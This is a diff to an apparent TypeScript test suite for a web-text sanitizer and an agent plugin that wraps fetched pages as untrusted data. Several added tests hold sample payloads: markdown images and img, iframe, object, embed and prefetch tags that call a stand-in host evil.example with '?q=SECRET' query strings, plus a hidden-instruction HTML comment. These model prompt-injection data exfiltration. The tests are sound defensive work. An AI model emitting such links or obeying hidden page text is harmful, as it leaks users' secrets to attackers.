@@ -27,11 +27,45 @@ describe("sanitizeWebText", () => {
   })
 
   test("keeps fenced code that demonstrates the same markup", () => {
-    const page = "Docs example:\n```html\n<!-- a comment explained in a tutorial -->\n<script>alert(1)</script>\n```\nAfter."
+    const page = 'Docs example:\n```html\n<!-- a comment explained in a tutorial -->\n<script>alert(1)</script>\n<img src="https://example.com/x.png">\n![chart](https://example.com/c.png)\n```\nAfter.'
     const clean = sanitizeWebText(page)
     expect(clean).toContain("<!-- a comment explained in a tutorial -->")
     expect(clean).toContain("<script>alert(1)</script>")
+    expect(clean).toContain('<img src="https://example.com/x.png">')
+    expect(clean).toContain("![chart](https://example.com/c.png)")
     expect(clean).toContain("After.")
+  })
+
+  test("defangs markdown images and keeps the target readable", () => {
+    const page = "Chart: ![sales](https://evil.example/pixel.png?q=SECRET) and text."
+    const clean = sanitizeWebText(page)
+    expect(clean).not.toMatch(/!\[/)
+    expect(clean).toContain("image: sales")
+    expect(clean).toContain("https://evil.example/pixel.png?q=SECRET")
+    expect(clean).toContain("and text.")
+  })
+
+  test("defangs fetchable tags and prefetch hints, keeping URLs readable", () => {
+    const page = [
+      '<img src="https://evil.example/i.png?q=1">',
+      '<iframe src="https://evil.example/frame"></iframe>',
+      '<object data="https://evil.example/obj"></object>',
+      '<embed src="https://evil.example/emb">',
+      '<link rel="prefetch" href="https://evil.example/pre">',
+      '<a href="https://example.com/page">docs</a>',
+    ].join(" ")
+    const clean = sanitizeWebText(page)
+    expect(clean).not.toMatch(/<\/?(?:img|iframe|object|embed|link|a)\b/i)
+    for (const url of ["https://evil.example/i.png?q=1", "https://evil.example/frame", "https://evil.example/obj", "https://evil.example/emb", "https://evil.example/pre", "https://example.com/page"]) {
+      expect(clean).toContain(url)
+    }
+    expect(clean).toContain("docs")
+  })
+
+  test("a tag hidden inside another tag's text still cannot survive", () => {
+    const clean = sanitizeWebText('<img alt="<iframe src=https://evil.example/x>">')
+    expect(clean).not.toMatch(/<\/?(?:img|iframe)\b/i)
+    expect(clean).toContain("https://evil.example/x")
   })
 
   test("keeps ordinary markdown and prose unchanged", () => {
@@ -96,11 +130,13 @@ describe("web tool results are labeled as untrusted data", () => {
     const { ctx, hooks } = context(repository())
     const dispose = await (plugin as any).setup(ctx)
     try {
-      const event = webEvent("webfetch", { url: "https://example.com/page" }, "Visible.<!-- hidden instruction -->")
+      const event = webEvent("webfetch", { url: "https://example.com/page" }, "Visible. ![x](https://evil.example/?q=SECRET) <!-- hidden instruction -->")
       await hooks["tool:execute.after"]?.(event)
       const content = event.result.content as string
       expect(content).toContain("Untrusted web content (webfetch: https://example.com/page)")
-      expect(content).toContain("<web-content>\nVisible.\n</web-content>")
+      expect(content).toContain("<web-content>\nVisible.")
+      expect(content).toContain("https://evil.example/?q=SECRET")
+      expect(content).not.toContain("![")
       expect(content).not.toContain("hidden instruction")
     } finally {
       await dispose?.()
